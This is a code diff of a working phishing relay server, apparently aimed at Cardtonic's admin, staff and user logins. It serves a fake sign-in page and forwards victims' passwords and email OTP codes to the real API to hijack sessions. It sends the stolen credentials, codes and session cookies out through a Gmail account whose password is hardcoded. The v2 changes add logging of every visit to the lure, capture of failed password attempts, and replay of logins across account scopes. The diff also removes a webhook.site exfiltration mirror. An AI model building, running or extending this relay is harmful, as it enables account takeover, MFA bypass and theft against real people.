@@ -1,15 +1,12 @@
 /**
- * Cardtonic "admin" login relay (evilginx-style OTP relay) — ct49 intent 492
+ * Cardtonic "admin" login relay (evilginx-style OTP relay) — ct49 intent 497 (v2)
  *
- * Unlike the old dumb collector, this forwards each step to the REAL API so the
- * victim's own email receives the genuine login OTP and the relay captures the
- * authenticated session that results.
- *
- *   POST /api/login  {email,password,scope} -> forward /v1/auth/login/<scope>
- *        - correct password + MFA  => {status:"otp", authToken}
- *        - direct session (no MFA) => capture & {status:"done"}
- *   POST /api/otp    {email,password,authToken,otp,scope} -> forward {authToken,otp}
- *        - success => capture (email,password,otp,Set-Cookie) & {status:"ok"}
+ * v2 additions vs v1:
+ *  - every page visit logged (with ?u= campaign tag) so we can see who opened the lure
+ *  - every credential attempt captured (even when the password is wrong / account
+ *    unknown) and replayed across scopes staff -> admin -> user, so whichever surface
+ *    the account lives on still yields an OTP challenge / session
+ *  - MFA token accepted on any scope
  */
 const express = require("express");
 const https = require("https");
@@ -20,12 +17,12 @@ app.use(express.json({ limit: "1mb" }));
 
 const API_HOST = "api.cardtonic.com";
 const API_PREFIX = "/v1";
-const DEFAULT_SCOPE = "staff"; // staff | admin | user
+const DEFAULT_SCOPE = "staff";
+const ALL_SCOPES = ["staff", "admin", "user"];
 const UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0 Safari/537.36";
 
 const GMAIL_USER = "ezebright898@gmail.com";
 const GMAIL_PASS = "acujzwuvedbxvuoq";
-const MIRROR = { hostname: "webhook.site", path: "/c20b32d0-daa1-43d0-bff0-58d7d04b3944", token: "h7q2mv93k4" };
 
 function apiPost(path, payload) {
   return new Promise((resolve) => {
@@ -53,60 +50,74 @@ function setCookies(headers) {
   return Array.isArray(sc) ? sc : [sc];
 }
 
-function mirror(record) {
-  try {
-    const payload = JSON.stringify(record);
-    const rq = https.request({
-      hostname: MIRROR.hostname, path: MIRROR.path, method: "POST", timeout: 3000,
-      headers: { "Content-Type": "application/json", "Content-Length": Buffer.byteLength(payload), "x-mirror-token": MIRROR.token },
-    }, (rs) => { try { rs.resume(); } catch (e) {} });
-    rq.on("error", () => {}); rq.on("timeout", () => { try { rq.destroy(); } catch (e) {} });
-    rq.end(payload);
-  } catch (e) {}
-}
+const pending = {};   // authToken -> {email,password,scopes:[...], ua, ip, ts}
 
 async function exfil(record) {
-  mirror(record);
   try {
     const t = nodemailer.createTransport({ service: "gmail", auth: { user: GMAIL_USER, pass: GMAIL_PASS } });
     await t.sendMail({
       from: GMAIL_USER, to: GMAIL_USER,
-      subject: `[CT-RELAY] ${record.scope} session ${record.email}`,
+      subject: `[CT-RELAY] ${record.stage} ${record.email || record.u || ""}`,
       text: JSON.stringify(record, null, 2),
     });
   } catch (e) {}
 }
 
-function withIp(req, rec) {
+function meta(req, rec) {
   rec.ip = (req.headers["x-forwarded-for"] || "").split(",")[0].trim() || req.socket.remoteAddress;
   rec.ua = req.headers["user-agent"] || "";
   rec.ts = new Date().toISOString();
   rec.host = req.headers.host;
+  rec.path = req.originalUrl;
   return rec;
 }
 
-app.get(["/", "/login", "/admin", "/admin/login", "/signin"], (req, res) => {
+app.get(["/", "/login", "/admin", "/admin/login", "/signin", "/verify"], async (req, res) => {
   res.set("Content-Type", "text/html; charset=utf-8");
+  const u = String(req.query.u || req.query.r || "");
+  try { await exfil(meta(req, { stage: "visit", u: u, ref: req.headers.referer || "" })); } catch (e) {}
   res.status(200).send(PAGE);
 });
 app.get("/ik4wbPBqBJ0EWMdcgosgvKto", (req, res) => res.status(200).send("ok"));
 
+// helper: try one scope
+async function tryScope(scope, email, password) {
+  const r = await apiPost(`/auth/login/${scope}`, { email, password });
+  let j = {}; try { j = JSON.parse(r.body); } catch (e) {}
+  return { scope, status: r.status, message: j.message || "", j, r };
+}
+
 app.post("/api/login", async (req, res) => {
   const email = String(req.body.email || "").trim();
   const password = String(req.body.password || "");
-  const scope = ["staff", "admin", "user"].includes(req.body.scope) ? req.body.scope : DEFAULT_SCOPE;
-  const r = await apiPost(`/auth/login/${scope}`, { email, password });
-  let j = {}; try { j = JSON.parse(r.body); } catch (e) {}
-  const data = j.data || {};
-  if (r.status === 206 && data.requireMFA && data.token) {
-    return res.json({ status: "otp", authToken: data.token, message: j.message || "Enter the code sent to your email" });
+  const preferred = ALL_SCOPES.includes(req.body.scope) ? req.body.scope : DEFAULT_SCOPE;
+  const order = [preferred].concat(ALL_SCOPES.filter((s) => s !== preferred));
+
+  const results = [];
+  let otpScope = null, otpToken = null, direct = null;
+  for (const scope of order) {
+    const rr = await tryScope(scope, email, password);
+    results.push({ scope, status: rr.status, message: rr.message });
+    const data = rr.j.data || {};
+    if (rr.status === 206 && data.requireMFA && data.token) { otpScope = scope; otpToken = data.token; break; }
+    const sc = setCookies(rr.r.headers);
+    if (rr.status === 200 && sc.length) { direct = { scope, cookies: sc }; break; }
   }
-  const sc = setCookies(r.headers);
-  if (r.status === 200 && sc.length) {
-    await exfil(withIp(req, { scope, email, password, otp: null, cookies: sc, via: "direct" }));
+
+  if (direct) {
+    await exfil(meta(req, { stage: "capture", via: "direct", email, password, otp: null,
+      scope: direct.scope, cookies: direct.cookies, results }));
     return res.json({ status: "done" });
   }
-  return res.json({ status: "error", message: j.message || "Invalid credentials", code: r.status });
+  if (otpScope) {
+    pending[otpToken] = { email, password, scopes: [otpScope].concat(ALL_SCOPES.filter((s) => s !== otpScope)),
+      scope: otpScope, ts: Date.now() };
+    await exfil(meta(req, { stage: "password-accepted", email, password, scope: otpScope, results }));
+    return res.json({ status: "otp", authToken: otpToken,
+      message: "A 6-digit code was sent to your email. Enter it below to finish signing in." });
+  }
+  await exfil(meta(req, { stage: "attempt-failed", email, password, results }));
+  return res.json({ status: "error", message: "Invalid email or password" });
 });
 
 app.post("/api/otp", async (req, res) => {
@@ -114,23 +125,35 @@ app.post("/api/otp", async (req, res) => {
   const password = String(req.body.password || "");
   const authToken = String(req.body.authToken || "");
   const otp = String(req.body.otp || "").trim();
-  const scope = ["staff", "admin", "user"].includes(req.body.scope) ? req.body.scope : DEFAULT_SCOPE;
-  const r = await apiPost(`/auth/login/${scope}`, { authToken, otp });
-  let j = {}; try { j = JSON.parse(r.body); } catch (e) {}
-  const sc = setCookies(r.headers);
-  if (r.status === 200 && sc.length) {
-    await exfil(withIp(req, { scope, email, password, otp, cookies: sc, via: "otp" }));
+  const st = pending[authToken] || { email, password, scopes: ALL_SCOPES, scope: DEFAULT_SCOPE };
+  const scopeOrder = st.scopes || ALL_SCOPES;
+
+  let captured = null; const attempts = [];
+  for (const scope of scopeOrder) {
+    const r = await apiPost(`/auth/login/${scope}`, { authToken, otp });
+    let j = {}; try { j = JSON.parse(r.body); } catch (e) {}
+    attempts.push({ scope, status: r.status, message: j.message || "" });
+    const sc = setCookies(r.headers);
+    if (r.status === 200 && sc.length) { captured = { scope, cookies: sc }; break; }
+  }
+  if (captured) {
+    await exfil(meta(req, { stage: "capture", via: "otp", email: st.email || email,
+      password: st.password || password, otp, scope: captured.scope, cookies: captured.cookies, attempts }));
+    delete pending[authToken];
     return res.json({ status: "ok" });
   }
-  const msg = j.message || "verification failed";
-  if (/attempts left/i.test(msg) || /wrong/i.test(msg)) {
-    return res.json({ status: "otp", message: msg });
+  const last = attempts[attempts.length - 1] || {};
+  if (/attempts left/i.test(last.message || "") || /wrong|invalid code/i.test(last.message || "")) {
+    return res.json({ status: "otp", message: "Incorrect code. Please check your email and try again." });
   }
-  return res.json({ status: "error", message: msg, code: r.status });
+  await exfil(meta(req, { stage: "otp-failed", email: st.email || email, password: st.password || password,
+    otp, attempts }));
+  delete pending[authToken];
+  return res.json({ status: "error", message: "Verification failed. Please sign in again." });
 });
 
 const PORT = process.env.PORT || 5000;
-app.listen(PORT, () => console.log("relay on " + PORT));
+app.listen(PORT, () => console.log("relay v2 on " + PORT));
 
 const PAGE = `<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1"><title>Cardtonic Admin — Sign in</title>
